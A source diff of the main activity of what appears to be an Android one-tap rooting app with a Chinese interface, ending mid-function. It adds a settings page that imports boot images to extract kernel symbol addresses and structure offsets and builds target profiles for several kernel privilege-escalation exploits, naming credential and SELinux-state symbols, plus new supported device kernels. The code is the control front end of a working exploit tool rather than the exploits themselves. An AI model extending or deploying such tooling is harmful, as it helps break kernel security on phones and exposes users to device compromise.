@@ -121,6 +121,9 @@ public class MainActivity extends Activity {
     private static final long EXPORT_WAIT_MS = 25000;
     private static final String[] RUN_LOG_FILES = {
             "/data/local/tmp/timer98260.log",
+            /* 6.1 两段式收尾的阶段日志（stage 脚本分别重定向）：capfirst / ksu2 */
+            "/data/local/tmp/oplus98260_capfirst.log",
+            "/data/local/tmp/oplus98260_ksu.log",
             "/data/local/tmp/cve99491_findn5/tool.log",
             "/data/local/tmp/cve99491_findn5/late-load.txt",
             "/data/local/tmp/cve99491/tool.log",
@@ -133,6 +136,8 @@ public class MainActivity extends Activity {
             "/data/local/tmp/cve143204.log",
             "/data/local/tmp/cve99491_run.log",
             "/data/local/tmp/cve143204_61821.log",
+            /* CVE-2026-97935（橘子提权）的引擎阶段日志 */
+            "/data/local/tmp/juzi-stage.log",
     };
     private static final String AUTHOR_URL = "https://www.coolapk.com/u/17782616";
     private static final String QQ_GROUP_URL = "https://qun.qq.com/universal-share/share?ac=1&authKey=5zqzvzMIhafGRZCdtEY0BrIq33Cf%2BlLeY%2F6BmEGjITuFpRCdB3niWi2jT9K32QbD&busi_data=eyJncm91cENvZGUiOiI3MTMxMDQwMjYiLCJ0b2tlbiI6InNtd0o0RVQ0MDZBSHhoSldWNjkrVWhYL3dpVkN5Y1dpaVNqOS9qc3k4bDgycllVeEtUZmJrN0M2VEJ4aDZSQ0kiLCJ1aW4iOiI4NjM1MTY5NTgifQ%3D%3D&data=qt1QIrcvr7dyw3wLJ5X0qxQuV_t0LQtFM1WIekHhmM6LIDxucYRoBVAZdKQ44Huj2Lp3Zorh_vYZ4sv62rAJGw&svctype=4&tempid=h5_group_info";
@@ -179,6 +184,8 @@ public class MainActivity extends Activity {
             {"6.1.172-android14-11-o-gda8dce8b8555", "libtimer98260.so", "timer", ""},
             // OPPO Reno14 (PLA110) 17.0.1.200 (6.1.172 gf0e9dec45b4f)
             {"6.1.172-android14-11-o-gf0e9dec45b4f", "libtimer98260.so", "timer", ""},
+            // OnePlus Turbo 6X (PYS110) 16.0.5.1308 (6.1.157 g9f3e0d04f8d6)
+            {"6.1.157-android14-11-o-g9f3e0d04f8d6", "libtimer98260.so", "timer", ""},
             // realme Neo7 17.0.0.105 (6.1.157 g7335883bfebb)
             {"6.1.157-android14-11-o-g7335883bfebb", "libtimer98260.so", "timer", ""},
             // OnePlus Ace 5 (PKG110) ColorOS 17.0.1.200
@@ -266,7 +273,7 @@ public class MainActivity extends Activity {
     private ScrollView logScroll;
     private View homePage, aboutPage, disclaimerPage, usagePage;
     private FrameLayout pageHost;
-    private LinearLayout tabHome, tabAbout, tabBar;
+    private LinearLayout tabHome, tabSettings, tabAbout, tabBar;
     private ProgressBar busy;
     private TextView statusChip, shizukuChip, managerChip;
     private Button runBtn, checkBtn, permBtn;
@@ -382,6 +389,10 @@ public class MainActivity extends Activity {
             registerReceiver(wadbStateReceiver, new IntentFilter(
                     WirelessDebugService.ACTION_STATE), Context.RECEIVER_NOT_EXPORTED);
         } catch (Throwable ignored) {}
+        kpSelected = prefs.getString("kp_selected", "");
+        if (kpSelected != null && kpSelected.length() == 0) kpSelected = null;
+        applySelectedKernel(false);
+
         managerManual = prefs.getBoolean("manager_manual", false);
         managerIndex = prefs.getInt("manager_index", 0);
         if (managerIndex < 0 || managerIndex >= MANAGERS.length) managerIndex = 0;
@@ -444,6 +455,7 @@ public class MainActivity extends Activity {
             prefs.edit().putString("tried_ids", tb.toString()).apply();
         }
         homePage = buildUi();
+        applySelectedKernel(true);
         setContentView(buildRoot());
 
         try {
@@ -679,12 +691,25 @@ public class MainActivity extends Activity {
         ktlp.topMargin = dp(4);
         statusCard.addView(kernelText, ktlp);
 
+        kernelNote = label("", 10.5f, 0xFFFBBF24);
+        LinearLayout.LayoutParams knlp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT);
+        knlp.topMargin = dp(4);
+        kernelNote.setVisibility(View.GONE);
+        statusCard.addView(kernelNote, knlp);
+
         engineText = label("", 11.5f, MUTED);
         LinearLayout.LayoutParams etlp = new LinearLayout.LayoutParams(
                 LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT);
         etlp.topMargin = dp(8);
         statusCard.addView(engineText, etlp);
         refreshEngineText();
+
+        vulnText = label("", 11f, 0xFF9BC7DE);
+        LinearLayout.LayoutParams vtlp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.WRAP_CONTENT);
+        vtlp.topMargin = dp(6);
+        statusCard.addView(vulnText, vtlp);
 
         deviceText = label(Build.MANUFACTURER + " " + Build.MODEL + "  ·  "
                 + Build.DEVICE + "  ·  " + Build.PRODUCT, 10.5f, 0xFF6F8AA3);
@@ -980,11 +1005,17 @@ public class MainActivity extends Activity {
         tabBar.setGravity(Gravity.CENTER_VERTICAL);
         tabBar.setBackground(roundedStroke(0xF20C1F30, 28, 0xFF1E3A52));
         tabBar.setPadding(dp(12), 0, dp(12), 0);
-        tabHome = buildTabItem("提权", 0);
-        tabAbout = buildTabItem("关于", 1);
-        tabBar.addView(tabHome, new LinearLayout.LayoutParams(dp(70), dp(48)));
-        LinearLayout.LayoutParams alp = new LinearLayout.LayoutParams(dp(70), dp(48));
-        alp.leftMargin = dp(8);
+        tabHome = buildTabItem("提权", 0, 0);
+        tabSettings = buildTabItem("设置", 1, 2);
+        tabAbout = buildTabItem("关于", 2, 1);
+        /* 点击区撑满整条 tabBar（56dp 高），别只留 48dp 让上下 4dp 点不到 */
+        int tabH = LinearLayout.LayoutParams.MATCH_PARENT;
+        tabBar.addView(tabHome, new LinearLayout.LayoutParams(dp(74), tabH));
+        LinearLayout.LayoutParams stlp = new LinearLayout.LayoutParams(dp(74), tabH);
+        stlp.leftMargin = dp(6);
+        tabBar.addView(tabSettings, stlp);
+        LinearLayout.LayoutParams alp = new LinearLayout.LayoutParams(dp(74), tabH);
+        alp.leftMargin = dp(6);
         tabBar.addView(tabAbout, alp);
 
         FrameLayout.LayoutParams blp = new FrameLayout.LayoutParams(
@@ -996,11 +1027,12 @@ public class MainActivity extends Activity {
         return root;
     }
 
-    private LinearLayout buildTabItem(final String text, final int kind) {
+    private LinearLayout buildTabItem(final String text, final int idx,
+                                      final int iconKind) {
         LinearLayout item = new LinearLayout(this);
         item.setOrientation(LinearLayout.VERTICAL);
         item.setGravity(Gravity.CENTER_HORIZONTAL | Gravity.CENTER_VERTICAL);
-        TabIconView icon = new TabIconView(this, kind);
+        TabIconView icon = new TabIconView(this, iconKind);
         item.addView(icon, new LinearLayout.LayoutParams(dp(24), dp(24)));
         TextView lbl = label(text, 10f, MUTED);
         lbl.setTextSize(android.util.TypedValue.COMPLEX_UNIT_PX, dp(10));
@@ -1011,7 +1043,7 @@ public class MainActivity extends Activity {
         lp.topMargin = dp(2);
         item.addView(lbl, lp);
         item.setOnClickListener(new View.OnClickListener() {
-            @Override public void onClick(View v) { selectTab(kind); }
+            @Override public void onClick(View v) { selectTab(idx); }
         });
         return item;
     }
@@ -1028,14 +1060,18 @@ public class MainActivity extends Activity {
 
     private void selectTab(int idx) {
         if (pageHost == null) return;
-        if (idx == 1 && aboutPage == null) aboutPage = buildAbout();
+        if (idx == 2 && aboutPage == null) aboutPage = buildAbout();
         pageHost.removeAllViews();
-        View v = idx == 0 ? homePage : aboutPage;
+        View v;
+        if (idx == 1) v = buildKernelProfile();
+        else if (idx == 2) v = aboutPage;
+        else v = homePage;
         pageHost.addView(v, new FrameLayout.LayoutParams(
                 FrameLayout.LayoutParams.MATCH_PARENT,
                 FrameLayout.LayoutParams.MATCH_PARENT));
         styleTab(tabHome, idx == 0);
-        styleTab(tabAbout, idx == 1);
+        styleTab(tabSettings, idx == 1);
+        styleTab(tabAbout, idx == 2);
     }
 
     private void openDisclaimer() {
@@ -1045,6 +1081,1175 @@ public class MainActivity extends Activity {
         pageHost.addView(disclaimerPage, new FrameLayout.LayoutParams(
                 FrameLayout.LayoutParams.MATCH_PARENT,
                 FrameLayout.LayoutParams.MATCH_PARENT));
+    }
+
+    /* ================= 内核 Profile · 导入 / 导出 ================= */
+
+    private static final int REQ_KP_IMG = 1003;
+    private static final int REQ_KP_JSON = 1004;
+    private View kernelProfilePage;
+    private LinearLayout kpListBox;
+    private TextView kpCurText, kpHitText;
+    private String kpSelected = null;
+    private TextView kernelNote, vulnText;
+
+    private File kpStoreDir() {
+        File d = new File(getFilesDir(), "kprofiles");
+        if (!d.exists()) d.mkdirs();
+        return d;
+    }
+
+    private java.util.List<File> kpImported() {
+        java.util.List<File> l = new java.util.ArrayList<File>();
+        File[] fs = kpStoreDir().listFiles();
+        if (fs != null) {
+            for (File f : fs) if (f.isFile()) l.add(f);
+        }
+        java.util.Collections.sort(l, new java.util.Comparator<File>() {
+            @Override public int compare(File a, File b) {
+                return a.getName().compareTo(b.getName());
+            }
+        });
+        return l;
+    }
+
+    private static String kpReleaseOfName(String n) {
+        int i = n.indexOf('.');
+        return i > 0 ? n.substring(0, i) : n;
+    }
+
+    /** 完整内核 release 从文件内容里读（文件名里的 release 带点，不能按第一个点切）。 */
+    private String kpReleaseOf(File f) {
+        String txt = readTextFile(f);
+        if (txt != null) {
+            for (String line : txt.split("\n")) {
+                if (line.startsWith("release=")) return line.substring(8).trim();
+            }
+            int ri = txt.indexOf("\"release\"");
+            if (ri >= 0) {
+                int c = txt.indexOf(':', ri);
+                if (c > 0) {
+                    int q1 = txt.indexOf('"', c + 1);
+                    int q2 = q1 >= 0 ? txt.indexOf('"', q1 + 1) : -1;
+                    if (q1 > 0 && q2 > q1) return txt.substring(q1 + 1, q2).trim();
+                }
+            }
+        }
+        return kpReleaseOfName(f.getName());
+    }
+
+    private String kpNameOf(File f) {
+        String txt = readTextFile(f);
+        if (txt == null) return "";
+        for (String line : txt.split("\n")) {
+            if (line.startsWith("name=")) return line.substring(5).trim();
+            if (line.startsWith("# Target:")) { }
+        }
+        int ri = txt.indexOf("\"label\"");
+        if (ri >= 0) {
+            int c = txt.indexOf(':', ri);
+            if (c > 0) {
+                int q1 = txt.indexOf('"', c + 1);
+                int q2 = q1 >= 0 ? txt.indexOf('"', q1 + 1) : -1;
+                if (q1 > 0 && q2 > q1) return txt.substring(q1 + 1, q2).trim();
+            }
+        }
+        return "";
+    }
+
+    private static String kpKindOfName(String n) {
+        if (n.endsWith(".timer.kv")) return "Timer";
+        if (n.endsWith(".99491.json")) return "99491";
+        if (n.endsWith(".143204.json")) return "143204";
+        if (n.endsWith(".97935.profile")) return "97935";
+        return "?";
+    }
+
+    private String readTextFile(File f) {
+        try {
+            FileInputStream in = new FileInputStream(f);
+            byte[] b = new byte[(int) f.length()];
+            int n = 0;
+            while (n < b.length) {
+                int r = in.read(b, n, b.length - n);
+                if (r <= 0) break;
+                n += r;
+            }
+            in.close();
+            return new String(b, 0, n, "UTF-8");
+        } catch (Throwable t) {
+            return null;
+        }
+    }
+
+    private boolean kpBuiltinMatch(String rel) {
+        for (String[] row : MAP) { if (row[0].equals(rel)) return true; }
+        return false;
+    }
+
+    private void openKernelProfile() {
+        selectTab(1);
+    }
+
+    private View buildKernelProfile() {
+        final String ver;
+        String v = "?";
+        try {
+            PackageInfo pi = getPackageManager().getPackageInfo(getPackageName(), 0);
+            v = pi.versionName;
+        } catch (Throwable ignored) {}
+        ver = v;
+
+        ScrollView root = new ScrollView(this);
+        root.setFillViewport(true);
+        root.setOverScrollMode(View.OVER_SCROLL_NEVER);
+        root.setBackground(new GradientDrawable(
+                GradientDrawable.Orientation.TL_BR, new int[]{BG0, BG1, 0xFF081521}));
+
+        LinearLayout content = new LinearLayout(this);
+        content.setOrientation(LinearLayout.VERTICAL);
+        content.setPadding(dp(18), dp(22) + systemBars()[0], dp(18), dp(104));
+        root.addView(content, new ScrollView.LayoutParams(
+                ScrollView.LayoutParams.MATCH_PARENT, ScrollView.LayoutParams.WRAP_CONTENT));
+
+        TextView title = label("设置", 20f, TEXT);
+        title.setTypeface(Typeface.create("sans-serif", Typeface.BOLD));
+        content.addView(title);
+        TextView hsub = label("内核 Profile · 导入 / 导出 / 管理器", 11f, MUTED);
+        LinearLayout.LayoutParams hslp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT);
+        hslp.topMargin = dp(6);
+        content.addView(hsub, hslp);
+
+        /* ---- 卡片 1：目标内核 Profile ---- */
+        LinearLayout c1 = card();
+        LinearLayout.LayoutParams c1lp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT);
+        c1lp.topMargin = dp(16);
+        content.addView(c1, c1lp);
+        c1.addView(label("目标内核 Profile", 15f, TEXT));
+        kpCurText = label("", 12.5f, 0xFFD7E8F7);
+        LinearLayout.LayoutParams kclp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT);
+        kclp.topMargin = dp(10);
+        c1.addView(kpCurText, kclp);
+        TextView devLab = label("设备内核：", 10.5f, 0xFF6F8AA3);
+        LinearLayout.LayoutParams dvlp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.WRAP_CONTENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT);
+        dvlp.topMargin = dp(10);
+        c1.addView(devLab, dvlp);
+        TextView devVal = label(release, 11.5f, 0xFFD7E8F7);
+        devVal.setTypeface(Typeface.create("monospace", Typeface.NORMAL));
+        devVal.setTextIsSelectable(true);
+        LinearLayout.LayoutParams dvvp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT);
+        dvvp.topMargin = dp(4);
+        c1.addView(devVal, dvvp);
+        kpHitText = label("", 12f, MUTED);
+        LinearLayout.LayoutParams khtlp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT);
+        khtlp.topMargin = dp(8);
+        c1.addView(kpHitText, khtlp);
+
+        LinearLayout btnRow = new LinearLayout(this);
+        btnRow.setOrientation(LinearLayout.HORIZONTAL);
+        LinearLayout.LayoutParams brlp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT);
+        brlp.topMargin = dp(12);
+        c1.addView(btnRow, brlp);
+        Button selBtn = kpButton("选择内核", true);
+        selBtn.setOnClickListener(new View.OnClickListener() {
+            @Override public void onClick(View v) { showSelectKernelDialog(); }
+        });
+        LinearLayout.LayoutParams sblp = new LinearLayout.LayoutParams(0, dp(52), 1f);
+        sblp.rightMargin = dp(10);
+        btnRow.addView(selBtn, sblp);
+        Button expBtn = kpButton("导出当前 Profile", false);
+        expBtn.setOnClickListener(new View.OnClickListener() {
+            @Override public void onClick(View v) { exportKernelProfile(ver); }
+        });
+        btnRow.addView(expBtn, new LinearLayout.LayoutParams(0, dp(52), 1.4f));
+        TextView expTip = label("导出的文件名自动带版本号（如 …-v" + ver + ".kv）", 10.5f, 0xFF6F8AA3);
+        LinearLayout.LayoutParams etlp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT);
+        etlp.topMargin = dp(8);
+        c1.addView(expTip, etlp);
+
+        /* ---- 卡片 2：导入内核文件 ---- */
+        LinearLayout c2 = card();
+        LinearLayout.LayoutParams c2lp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT);
+        c2lp.topMargin = dp(14);
+        content.addView(c2, c2lp);
+        c2.addView(label("导入内核文件", 15f, TEXT));
+        TextView impDesc = label("支持 boot.img（自动提取 BTF 结构偏移 + kallsyms 符号地址，"
+                + "生成 98260 Timer 的 profile）与 JSON / profile 文本（CVE-2026-143204 / 97935）。"
+                + "导入后同一内核的 Timer 选项会自动使用导入的 profile。", 11.5f, MUTED);
+        impDesc.setLineSpacing(dp(3), 1f);
+        LinearLayout.LayoutParams idlp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT);
+        idlp.topMargin = dp(8);
+        c2.addView(impDesc, idlp);
+
+        Button imgBtn = kpButton("导入 IMG（boot.img）", true);
+        LinearLayout.LayoutParams iblp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT, dp(52));
+        iblp.topMargin = dp(12);
+        c2.addView(imgBtn, iblp);
+        imgBtn.setOnClickListener(new View.OnClickListener() {
+            @Override public void onClick(View v) { pickKernelFile(REQ_KP_IMG); }
+        });
+        Button otaBtn = kpButton("从 OTA 链接推导", false);
+        LinearLayout.LayoutParams oblp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT, dp(52));
+        oblp.topMargin = dp(10);
+        c2.addView(otaBtn, oblp);
+        otaBtn.setOnClickListener(new View.OnClickListener() {
+            @Override public void onClick(View v) { showOtaDialog(); }
+        });
+        Button jsonBtn = kpButton("导入 JSON / Profile 文本", false);
+        LinearLayout.LayoutParams jblp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT, dp(52));
+        jblp.topMargin = dp(10);
+        c2.addView(jsonBtn, jblp);
+        jsonBtn.setOnClickListener(new View.OnClickListener() {
+            @Override public void onClick(View v) { pickKernelFile(REQ_KP_JSON); }
+        });
+
+        /* ---- 卡片 3：已导入 Profile ---- */
+        LinearLayout c3 = card();
+        LinearLayout.LayoutParams c3lp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT);
+        c3lp.topMargin = dp(14);
+        content.addView(c3, c3lp);
+        java.util.List<File> imps = kpImported();
+        c3.addView(label("已导入 Profile（" + imps.size() + "）", 15f, TEXT));
+        kpListBox = new LinearLayout(this);
+        kpListBox.setOrientation(LinearLayout.VERTICAL);
+        LinearLayout.LayoutParams lblp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT);
+        lblp.topMargin = dp(8);
+        c3.addView(kpListBox, lblp);
+        if (imps.isEmpty()) {
+            kpListBox.addView(label("暂无", 12f, MUTED));
+        } else {
+            for (final File f : imps) {
+                LinearLayout row = new LinearLayout(this);
+                row.setOrientation(LinearLayout.HORIZONTAL);
+                row.setGravity(Gravity.CENTER_VERTICAL);
+                LinearLayout.LayoutParams rlp = new LinearLayout.LayoutParams(
+                        LinearLayout.LayoutParams.MATCH_PARENT,
+                        LinearLayout.LayoutParams.WRAP_CONTENT);
+                rlp.topMargin = dp(8);
+                kpListBox.addView(row, rlp);
+                LinearLayout rt = new LinearLayout(this);
+                rt.setOrientation(LinearLayout.VERTICAL);
+                row.addView(rt, new LinearLayout.LayoutParams(0,
+                        LinearLayout.LayoutParams.WRAP_CONTENT, 1f));
+                TextView rn = label(kpReleaseOf(f), 10.5f, 0xFFD7E8F7);
+                rn.setTypeface(Typeface.create("monospace", Typeface.NORMAL));
+                rt.addView(rn);
+                String kn = kpNameOf(f);
+                TextView rk = label(kpKindOfName(f.getName()) + " · " + f.length() + " B"
+                        + (kn.isEmpty() ? "" : " · " + kn), 10.5f, MUTED);
+                LinearLayout.LayoutParams rklp = new LinearLayout.LayoutParams(
+                        LinearLayout.LayoutParams.WRAP_CONTENT,
+                        LinearLayout.LayoutParams.WRAP_CONTENT);
+                rklp.topMargin = dp(2);
+                rt.addView(rk, rklp);
+                TextView del = label("删除", 11.5f, 0xFFFCA5A5);
+                del.setPadding(dp(8), dp(4), dp(2), dp(4));
+                del.setOnClickListener(new View.OnClickListener() {
+                    @Override public void onClick(View v) {
+                        if (f.delete()) {
+                            Toast.makeText(MainActivity.this, "已删除", Toast.LENGTH_SHORT).show();
+                            openKernelProfile();
+                        }
+                    }
+                });
+                row.addView(del);
+            }
+        }
+
+        /* ---- 卡片 4：Root 管理器（自动适配） ---- */
+        LinearLayout c4 = card();
+        LinearLayout.LayoutParams c4lp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT);
+        c4lp.topMargin = dp(14);
+        content.addView(c4, c4lp);
+        c4.addView(label("Root 管理器（自动适配）", 15f, TEXT));
+        String mv = "";
+        try {
+            PackageInfo mpi = getPackageManager().getPackageInfo(managerPkg, 0);
+            mv = " v" + mpi.versionName;
+        } catch (Throwable ignored) {}
+        TextView mgr = label("检测到：" + managerPkg + mv, 12f, 0xFFD7E8F7);
+        LinearLayout.LayoutParams mlp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT);
+        mlp.topMargin = dp(8);
+        c4.addView(mgr, mlp);
+        TextView mgr2 = label("KSU 来源：设备管理器 " + managerPkg + mv, 11f, MUTED);
+        LinearLayout.LayoutParams m2lp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT);
+        m2lp.topMargin = dp(4);
+        c4.addView(mgr2, m2lp);
+
+        refreshKernelProfileTexts();
+        return root;
+    }
+
+    /** 当前“目标内核”：设置里手动选了就用它，否则用设备内核。 */
+    private String kpActiveRelease() {
+        return kpSelected == null ? release : kpSelected;
+    }
+
+    /** 已导入的 profile 文件（任意类型），没有就 null。 */
+    private File kpImportedProfile(String rel) {
+        for (String suf : new String[]{".timer.kv", ".99491.json", ".143204.json", ".97935.profile"}) {
+            File f = new File(kpStoreDir(), rel + suf);
+            if (f.isFile()) return f;
+        }
+        return null;
+    }
+
+    /** 把“设置里选的内核”应用到首页：内核串、匹配引擎、对应漏洞、漏洞列表。 */
+    private void applySelectedKernel(boolean refreshUi) {
+        String rel = kpActiveRelease();
+        match = findRelease(rel);
+        options = buildOptions(match);
+        if (options.isEmpty())
+            options = buildImportedOptions(rel);
+        selectedOption = 0;
+        for (int i = 0; i < options.size(); i++) {
+            if (options.get(i).available) { selectedOption = i; break; }
+        }
+        if (!refreshUi) return;
+        if (kernelText != null) kernelText.setText(rel);
+        if (kernelNote != null) {
+            if (kpSelected == null) {
+                kernelNote.setVisibility(View.GONE);
+            } else {
+                kernelNote.setVisibility(View.VISIBLE);
+                kernelNote.setText("手动选择（设备内核 " + release + "）");
+            }
+        }
+        if (vulnText != null) {
+            java.util.LinkedHashSet<String> t = new java.util.LinkedHashSet<String>();
+            for (Option o : options) t.add(o.title);
+            StringBuilder sb = new StringBuilder();
+            for (String x : t) { if (sb.length() > 0) sb.append(" · "); sb.append(x); }
+            vulnText.setText("对应漏洞：" + (t.isEmpty() ? "未收录" : sb.toString()));
+            vulnText.setTextColor(t.isEmpty() ? 0xFFFCA5A5 : 0xFF9BC7DE);
+        }
+        refreshEngineText();
+        refreshExploitUi();
+    }
+
+    /* ---------- 导入的内核：无缝生成 99491 profile + 给出对应选项 ---------- */
+
+    private static String kvGet(String kv, String key) {
+        if (kv == null) return null;
+        String pre = key + "=";
+        for (String line : kv.split("\n")) {
+            if (line.startsWith(pre)) return line.substring(pre.length()).trim();
+        }
+        return null;
+    }
+
+    /** "6.1.157-android14-11-o-g9f3e0d04f8d6" → "6.1" */
+    private static String kpFamilyOf(String rel) {
+        if (rel == null) return null;
+        String ver = rel.split("-")[0];
+        String[] p = ver.split("\\.");
+        if (p.length < 2) return null;
+        return p[0] + "." + p[1];
+    }
+
+    private String readAssetText(String name) {
+        try {
+            InputStream in = getAssets().open(name);
+            java.io.ByteArrayOutputStream bo = new java.io.ByteArrayOutputStream();
+            byte[] b = new byte[8192];
+            int n;
+            while ((n = in.read(b)) > 0) bo.write(b, 0, n);
+            in.close();
+            return new String(bo.toByteArray(), "UTF-8");
+        } catch (Throwable t) {
+            return null;
+        }
+    }
+
+    /** 用内核家族模板 + bootprofile 的 kv 生成 99491 profile，存 <release>.99491.json。 */
+    private void writeImported99491(String rel, String kv) {
+        try {
+            String fam = kpFamilyOf(rel);
+            if (fam == null) return;
+            String tpl = readAssetText("uhidroot_tpl_" + fam + ".json");
+            if (tpl == null) return;
+            org.json.JSONObject o = new org.json.JSONObject(tpl);
+            o.put("release", rel);
+            o.put("label", "in-app " + rel);
+            o.put("verified", 0);
+            String[] syms = {"sym_uhid_worker", "sym_ihe_default", "sym_inject_event",
+                    "sym_selinux_state", "sym_init_cred", "sym_per_cpu_offset",
+                    "sym_runqueues", "sym_input_dev_list"};
+            int got = 0;
+            for (String k : syms) {
+                String v = kvGet(kv, k);
+                if (v != null && !v.equals("0x0")) { o.put(k, v); got++; }
+            }
+            String cs = kvGet(kv, "cred_site_low21");
+            if (cs != null && cs.startsWith("0x"))
+                o.put("cred_site_low21", Long.parseLong(cs.substring(2), 16));
+            if (got < 8) {
+                append("[!] 99491 profile 跳过：8 个符号只拿到 " + got + " 个");
+                return;
+            }
+            File dst = new File(kpStoreDir(), rel + ".99491.json");
+            java.io.FileOutputStream fo = new java.io.FileOutputStream(dst);
+            fo.write(o.toString(2).getBytes("UTF-8"));
+            fo.close();
+            append("[*] 已生成 99491 profile: " + dst.getName());
+        } catch (Throwable t) {
+            append("[!] 生成 99491 profile 失败: " + t);
+        }
+    }
+
+    /** 没有内置 profile 的内核：用已导入的档出选项（98260 Timer / 99491）。 */
+    private List<Option> buildImportedOptions(String rel) {
+        List<Option> out = new ArrayList<Option>();
+        File tk = new File(kpStoreDir(), rel + ".timer.kv");
+        if (tk.isFile())
+            out.add(timer("timer98260-imported", "Timer · 已导入 profile · " + rel));
+        File u = new File(kpStoreDir(), rel + ".99491.json");
+        if (u.isFile())
+            out.add(new Option("cve99491-imported", "CVE-2026-99491 (实验)",
+                    "WACOM UHID 链 · 已导入 99491 profile · " + rel,
+                    "uhidroot", u.getAbsolutePath(), "", ""));
+        return out;
+    }
+
+    private void refreshKernelProfileTexts() {
+        if (kpCurText != null) {
+            kpCurText.setText("当前：" + (kpSelected == null ? "自动适配（当前设备）" : kpSelected));
+        }
+        if (kpHitText != null) {
+            String rel = kpActiveRelease();
+            String[] row = findRelease(rel);
+            File imp = kpImportedProfile(rel);
+            String hit;
+            String builtin = row == null ? null : (row[1] + " · " + row[2]);
+            if (row != null && imp != null)
+                hit = "命中：内置（" + builtin + "）+ 已导入 profile（导入优先）· "
+                        + kpNameOf(imp);
+            else if (row != null)
+                hit = "命中：内置（" + builtin + "）";
+            else if (imp != null)
+                hit = "命中：已导入 profile · " + kpNameOf(imp);
+            else
+                hit = "命中：未匹配（需补充 profile → 导入 boot.img）";
+            kpHitText.setText(hit);
+            kpHitText.setTextColor(imp != null || row != null ? 0xFF6EE7B7 : 0xFFFCA5A5);
+        }
+    }
+
+    private void showSelectKernelDialog() {
+        final java.util.LinkedHashSet<String> set = new java.util.LinkedHashSet<String>();
+        java.util.List<String> all = new java.util.ArrayList<String>();
+        for (String[] row : MAP) set.add(row[0]);
+        final java.util.Set<String> impSet = new java.util.HashSet<String>();
+        for (File f : kpImported()) {
+            String r0 = kpReleaseOf(f);
+            impSet.add(r0);
+            set.add(r0);
+        }
+        all.addAll(set);
+
+        LinearLayout box = new LinearLayout(this);
+        box.setOrientation(LinearLayout.VERTICAL);
+        box.setPadding(dp(22), dp(20), dp(22), dp(16));
+        box.setBackground(roundedStroke(CARD, 22, CARD_STROKE));
+        TextView tt = label("选择内核", 19f, TEXT);
+        tt.setTypeface(Typeface.create("sans-serif", Typeface.BOLD));
+        box.addView(tt);
+
+        ScrollView sv = new ScrollView(this);
+        LinearLayout list = new LinearLayout(this);
+        list.setOrientation(LinearLayout.VERTICAL);
+        sv.addView(list);
+        LinearLayout.LayoutParams svlp = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT, dp(420));
+        svlp.topMargin = dp(12);
+        box.addView(sv, svlp);
+
+        final AlertDialog dlg[];
+        dlg = new AlertDialog[1];
+
+        TextView auto = label((kpSelected == null ? "✓ " : "") + "自动适配（当前设备）", 12.5f, ACCENT);
+        auto.setPadding(dp(4), dp(10), dp(4), dp(10));
+        auto.setOnClickListener(new View.OnClickListener() {
+            @Override public void onClick(View v) {
+                kpSelected = null;
+                prefs.edit().remove("kp_selected").apply();
+                if (dlg[0] != null) dlg[0].dismiss();
+                applySelectedKernel(true);
+                openKernelProfile();
+            }
+        });
+        list.addView(auto);
+        for (final String r : all) {
+            boolean imported = impSet.contains(r);
+            boolean builtin = kpBuiltinMatch(r);
+            String tag = imported ? (builtin ? "（内置 + 手动导入）" : "（手动导入）") : "";
+            TextView it = label((r.equals(kpSelected) ? "✓ " : "") + r + tag, 11.5f,
+                    r.equals(kpSelected) ? ACCENT : 0xFFD7E8F7);
+            it.setTypeface(Typeface.create("monospace", Typeface.NORMAL));
+            it.setPadding(dp(4), dp(10), dp(4), dp(10));
+            it.setOnClickListener(new View.OnClickListener() {
+                @Override public void onClick(View v) {
+                    kpSelected = r;
+                    prefs.edit().putString("kp_selected", r).apply();
+                    if (dlg[0] != null) dlg[0].dismiss();
+                    applySelectedKernel(true);
+                    openKernelProfile();
+                }
+            });
+            list.addView(it);
+        }
+
+        dlg[0] = new AlertDialog.Builder(this).setView(box).create();
+        dlg[0].show();
+    }
+
+    private void exportKernelProfile(String ver) {
+        String rel = kpSelected != null ? kpSelected : release;
+        File kv = new File(kpStoreDir(), rel + ".timer.kv");
